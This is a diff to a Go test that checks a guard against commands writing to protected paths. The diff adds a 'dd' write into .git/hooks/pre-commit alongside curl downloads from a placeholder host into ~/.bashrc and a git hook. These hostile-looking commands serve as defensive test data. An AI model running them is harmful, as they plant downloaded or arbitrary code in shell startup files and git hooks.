@@ -92,6 +92,7 @@ func TestProtectedPathsSeeOutputOptions(t *testing.T) {
 	for _, cmd := range []string{
 		"curl -o ~/.bashrc https://x.test/a",
 		"curl -fsSLo .git/hooks/pre-commit https://x.test/a",
+		"dd if=f of=.git/hooks/pre-commit",
 		"go build -o .git/hooks/pre-commit .",
 		"cp --target-directory=.git/hooks pre-commit",
 	} {
